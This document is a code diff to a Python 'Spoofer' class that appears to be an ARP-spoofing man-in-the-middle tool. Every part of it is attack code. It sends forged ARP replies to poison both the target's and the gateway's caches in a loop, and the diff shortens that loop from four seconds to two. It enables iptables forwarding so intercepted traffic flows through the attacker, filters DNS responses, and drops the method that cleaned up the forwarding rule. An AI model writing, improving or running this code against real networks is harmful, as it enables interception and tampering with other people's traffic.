@@ -13,6 +13,7 @@ class Spoofer(Thread):
     dns_1_ip : str
     dns_2_ip : str
     running : bool
+    
 
     def __init__(self,target_ip : str, interface : str) -> None:
         Thread.__init__(self)
@@ -86,15 +87,9 @@ class Spoofer(Thread):
 
     def allow_forwarding_firewall(self) -> None:
         try:
-            subprocess.run(['sudo','iptables','-A','FORWARD','-i',self.interface,'-o',interface,'-j','ACCEPT'])
+            subprocess.run(['sudo','iptables','-A','FORWARD','-i',self.interface,'-o',self.interface,'-j','ACCEPT'])
         except Exception as e:
             raise Exception(f"Failed to allow forwarding through firewall: {e}")
-
-    def disallow_forwarding_firewall(self) -> None:
-        try:
-            subprocess.run(['sudo','iptables','-D','FORWARD'])
-        except Exception as e:
-            raise Exception(f"Failed to disallow forwarding through firewall")
 
     def filter_responses_dns_server(self) -> None:
         try:
@@ -133,15 +128,16 @@ class Spoofer(Thread):
 
     @staticmethod
     def spoofing(target_ip : str, spoofed_ip : str, target_mac : str) -> None:
+        conf.verb = False
         spoofing_packet = ARP(op = "is-at",psrc=spoofed_ip, pdst = target_ip, hwdst = target_mac)
-        send(spoofing_packet, verbose = False)
+        send(spoofing_packet)
 
     def run(self) -> None:
         self.running = True
         while self.running:
             Spoofer.spoofing(self.gateway_ip,self.target_ip,self.gateway_mac)
             Spoofer.spoofing(self.target_ip,self.gateway_ip,self.target_mac)
-            time.sleep(4)
+            time.sleep(2)
 
     def stop(self) -> None:
         self.running = False
